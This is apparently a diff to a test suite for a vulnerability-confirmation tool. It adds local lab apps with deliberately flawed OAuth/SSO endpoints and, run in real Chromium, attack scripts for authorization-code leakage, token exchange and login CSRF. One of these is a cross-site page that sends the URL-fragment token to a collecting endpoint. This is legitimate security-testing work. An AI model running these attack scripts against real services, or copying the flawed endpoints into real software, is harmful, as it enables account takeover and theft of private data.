@@ -58,6 +58,9 @@ interface Defenses {
   readonly stateBoundToBrowser: boolean
 }
 
+/** What the token endpoint answers: the profile itself, or an access token `/api/profile` is read with. */
+type TokenAnswer = 'profile' | 'access_token'
+
 const NO_DEFENSES: Defenses = {
   registeredRedirectOnly: false,
   confidentialClient: false,
@@ -80,10 +83,15 @@ function cookieOf(req: http.IncomingMessage, name: string): string | null {
   return null
 }
 
-async function startApp(defenses: Defenses): Promise<App> {
+async function startApp(
+  defenses: Defenses,
+  tokenAnswer: TokenAnswer = 'profile',
+  preferenceCookie = false,
+): Promise<App> {
   const notes = new Map<string, string>()
   const sessions = new Map<string, string>([[SESSION, PRINCIPAL_A]])
   const authCodes = new Map<string, string>()
+  const accessTokens = new Map<string, string>()
   const ssoCodes = new Map<string, { user: string; state: string }>()
   const redeemed = { count: 0 }
   let origin = ''
@@ -131,7 +139,18 @@ async function startApp(defenses: Defenses): Promise<App> {
         if (owner === undefined) return json(400, { error: 'invalid_grant' })
         authCodes.delete(form.get('code') ?? '')
         redeemed.count += 1
+        if (tokenAnswer === 'access_token') {
+          const token = `at_${mint()}`
+          accessTokens.set(token, owner)
+          return json(200, { access_token: token, token_type: 'Bearer' })
+        }
         return json(200, { user: owner, note: notes.get(owner) ?? '' })
+      }
+      if (req.method === 'GET' && url.pathname === '/api/profile') {
+        const bearer = (req.headers.authorization ?? '').replace(/^Bearer /, '')
+        const reader = accessTokens.get(bearer)
+        if (reader === undefined) return json(401, { error: 'invalid_token' })
+        return json(200, { user: reader, note: notes.get(reader) ?? '' })
       }
       if (req.method === 'GET' && url.pathname === '/sso/start') {
         if (user === undefined) return html(401, 'sign in first')
@@ -163,6 +182,10 @@ async function startApp(defenses: Defenses): Promise<App> {
         })
       }
       if (req.method === 'GET' && url.pathname === '/account') {
+        if (preferenceCookie && cookieOf(req, 'pref') === null)
+          return html(200, '<p id="who">signed out</p>', {
+            'set-cookie': `pref=${mint()}; Path=/; SameSite=Lax`,
+          })
         if (user === undefined) return html(200, '<p id="who">signed out</p>')
         return html(200, `<p id="who">${user}</p><p id="note">${notes.get(user) ?? ''}</p>`)
       }
@@ -255,7 +278,7 @@ function hostFor(app: App) {
 }
 
 /** 3A: the same script runs against every twin (it never assumes the code reached the cross-site origin). */
-const CREDENTIAL_LEAK_SCRIPT = `
+const credentialLeakScript = (baselineRead: string, followUp: string): string => `
   const { owner, anon } = kovo.users
   if (!owner) throw new Error('needs an authenticated user')
   const canary = kovo.mint('victimCanary')
@@ -266,12 +289,13 @@ const CREDENTIAL_LEAK_SCRIPT = `
     method: 'POST',
     form: { grant_type: 'authorization_code', redirect_uri: redirectUri },
   })
+  ${baselineRead}
   const page = await xs.newPage(owner)
   await page.goto(\`\${kovo.origin}/oauth/authorize?client_id=app&redirect_uri=\${encodeURIComponent(redirectUri)}\`)
   await page.close()
   const cb = xs.requests().find(r => r.path === '/cb')
   console.log('leaked', cb ? 'yes' : 'no')
-  await anon.fetch('/oauth/token', {
+  const redeemed = await anon.fetch('/oauth/token', {
     method: 'POST',
     form: {
       grant_type: 'authorization_code',
@@ -279,10 +303,11 @@ const CREDENTIAL_LEAK_SCRIPT = `
       code: cb?.query.code ?? 'no-code-reached-the-cross-site-origin',
     },
   })
+  ${followUp}
 `
 
 /** 3B: attacker mints its own callback, a fresh victim context receives it cross-site, a third context is the control. */
-const LOGIN_CSRF_SCRIPT = `
+const loginCsrfScript = (visits: number): string => `
   const { owner, anon } = kovo.users
   if (!owner) throw new Error('needs an authenticated user')
   const canary = kovo.mint('victimCanary')
@@ -297,7 +322,7 @@ const LOGIN_CSRF_SCRIPT = `
     '/login-control': \`<script>location.assign(\${JSON.stringify(tamperedUrl)})</script>\`,
   })
   const victim = await xs.newPage(anon)
-  await victim.goto(\`\${kovo.origin}/account\`)
+  for (let i = 0; i < ${visits}; i++) await victim.goto(\`\${kovo.origin}/account\`)
   await victim.goto(\`\${xs.origin}/login-victim\`)
   await victim.waitForURL(u => u.origin === kovo.origin)
   await victim.goto(\`\${kovo.origin}/account\`)
@@ -309,6 +334,19 @@ const LOGIN_CSRF_SCRIPT = `
   await control.goto(\`\${kovo.origin}/account\`)
   await control.close()
 `
+
+const CREDENTIAL_LEAK_SCRIPT = credentialLeakScript('', '')
+/** 3A one hop later: the redeemed token, not the redemption's own answer, opens the private profile. */
+const DERIVED_LEAK_SCRIPT = credentialLeakScript(
+  "await anon.fetch('/api/profile')",
+  `const { access_token } = await redeemed.json()
+  await anon.fetch('/api/profile', {
+    headers: access_token ? { authorization: 'Bearer ' + access_token } : {},
+  })`,
+)
+const LOGIN_CSRF_SCRIPT = loginCsrfScript(1)
+/** 3B where the first visit sets a preference cookie: the readback that presents it is the second one. */
+const PREFERENCE_SCRIPT = loginCsrfScript(2)
 
 let chromiumGap: string | null = null
 before(async () => {
@@ -328,8 +366,14 @@ describe('browser_sso live settlement (real Chromium)', () => {
     for (const app of apps) await app.close()
   })
 
-  async function run(defenses: Defenses, oracle: string, script: string) {
-    const app = await startApp(defenses)
+  async function run(
+    defenses: Defenses,
+    oracle: string,
+    script: string,
+    tokenAnswer: TokenAnswer = 'profile',
+    preferenceCookie = false,
+  ) {
+    const app = await startApp(defenses, tokenAnswer, preferenceCookie)
     apps.push(app)
     const result = await hostFor(app).runProofScript({ oracle, script })
     return { app, result }
@@ -341,6 +385,41 @@ describe('browser_sso live settlement (real Chromium)', () => {
     assert.equal(result.confirmed, true, JSON.stringify(result, null, 2))
     assert.match(JSON.stringify(result.receipt), /"vulnClass":"sso_credential_leak"/)
     assert.ok(app.redeemed.count > 0, 'the leaked code really redeemed')
+  })
+
+  test('3A vulnerable: the leaked code redeems into an access token that reads the profile', async t => {
+    if (chromiumGap) return t.skip(chromiumGap)
+    const { result } = await run(
+      NO_DEFENSES,
+      'sso_credential_leak',
+      DERIVED_LEAK_SCRIPT,
+      'access_token',
+    )
+    assert.equal(result.confirmed, true, JSON.stringify(result, null, 2))
+  })
+
+  test('3A clean twins one hop later: registered redirect_uri, confidential client (0 FP)', async t => {
+    if (chromiumGap) return t.skip(chromiumGap)
+    for (const defense of ['registeredRedirectOnly', 'confidentialClient'] as const) {
+      const defenses = { ...NO_DEFENSES, [defense]: true }
+      const { app, result } = await run(
+        defenses,
+        'sso_credential_leak',
+        DERIVED_LEAK_SCRIPT,
+        'access_token',
+      )
+      assert.equal(result.confirmed, false, JSON.stringify(result, null, 2))
+      assert.equal(app.redeemed.count, 0)
+    }
+  })
+
+  test('3B beside a preference cookie set before the callback: confirms, and its state-bound twin does not', async t => {
+    if (chromiumGap) return t.skip(chromiumGap)
+    const vulnerable = await run(NO_DEFENSES, 'sso_login_csrf', PREFERENCE_SCRIPT, 'profile', true)
+    assert.equal(vulnerable.result.confirmed, true, JSON.stringify(vulnerable.result, null, 2))
+    const bound = { ...NO_DEFENSES, stateBoundToBrowser: true }
+    const clean = await run(bound, 'sso_login_csrf', PREFERENCE_SCRIPT, 'profile', true)
+    assert.equal(clean.result.confirmed, false, JSON.stringify(clean.result, null, 2))
   })
 
   test('3A clean twin: registered redirect_uri allow-list never leaks the code (0 FP)', async t => {
@@ -460,6 +539,12 @@ async function startBearerApp(defenses: BearerDefenses): Promise<BearerApp> {
         )
       }
       if (req.method === 'GET' && url.pathname === '/app/callback') return html(200, 'callback')
+      if (req.method === 'POST' && url.pathname === '/oauth/exchange') {
+        const owner = tokens.get(new URLSearchParams(body).get('code') ?? '')
+        return owner === undefined
+          ? json(400, { error: 'invalid_grant' })
+          : json(200, { ticket: issue(owner) })
+      }
       if (req.method === 'GET' && url.pathname === '/api/me') {
         const auth = req.headers.authorization ?? ''
         const owner = auth.startsWith('Bearer ') ? tokens.get(auth.slice(7)) : undefined
@@ -653,6 +738,32 @@ const POSTMESSAGE_BEARER_SCRIPT = `
   }
 `
 
+/**
+ * The captured value is exchanged for a second token, and that one reads the profile. The broker redacts a value under a
+ * credential-named JSON key (`access_token`) before the script sees it, so this app names its token `ticket`.
+ */
+const EXCHANGED_BEARER_SCRIPT = `
+  const { owner, anon } = kovo.users
+  if (!owner) throw new Error('needs an authenticated user')
+  const canary = kovo.mint('victimCanary')
+  await owner.fetch('/profile/note', { method: 'POST', json: { note: canary } })
+  const xs = await kovo.crossSite({
+    '/cb': "<script>fetch('/collect?' + location.hash.slice(1))</script>",
+  })
+  await anon.fetch('/oauth/exchange', { method: 'POST', form: { grant_type: 'authorization_code' } })
+  await anon.fetch('/api/me')
+  const page = await xs.newPage(owner)
+  await page.goto(\`\${kovo.origin}/oauth/implicit?redirect_uri=\${encodeURIComponent(xs.origin + '/cb')}\`)
+  const collected = await xs.waitForRequest('/collect', { timeout: 3000 })
+  await page.close()
+  const redeemed = await anon.fetch('/oauth/exchange', {
+    method: 'POST',
+    form: { grant_type: 'authorization_code', code: collected.query.access_token },
+  })
+  const { ticket } = await redeemed.json()
+  await anon.fetch('/api/me', { headers: { Authorization: \`Bearer \${ticket}\` } })
+`
+
 describe('browser_sso 3A bearer redemption through the real run broker (real Chromium)', () => {
   const apps: BearerApp[] = []
   const priorLocalLab = process.env.KOVO_ALLOW_LOCAL_LAB
@@ -719,6 +830,16 @@ describe('browser_sso 3A bearer redemption through the real run broker (real Chr
   test('3A vulnerable: a postMessage token is admitted as an anonymous Authorization: Bearer', async t => {
     if (chromiumGap) return t.skip(chromiumGap)
     assertAdmittedBearer(await run(BEARER_NO_DEFENSES, POSTMESSAGE_BEARER_SCRIPT))
+  })
+
+  test('3A vulnerable: a token the redemption itself handed back reads the profile', async t => {
+    if (chromiumGap) return t.skip(chromiumGap)
+    const out = await run(BEARER_NO_DEFENSES, EXCHANGED_BEARER_SCRIPT)
+    assert.equal(out.result.confirmed, true, JSON.stringify(out.result, null, 2))
+    assert.equal(out.app.bearerReads.count, 2, 'one authenticated read per round')
+    // The broker saw the token in an answer of this run: no callback artifact was presented as a bearer.
+    assert.equal(out.admitted, 0)
+    assert.ok(out.counters.includes('coding_prove.browser_sso.derived_credential_confirmed'))
   })
 
   test('3A clean twin: a registered callback origin never hands the token cross-site (0 FP)', async t => {
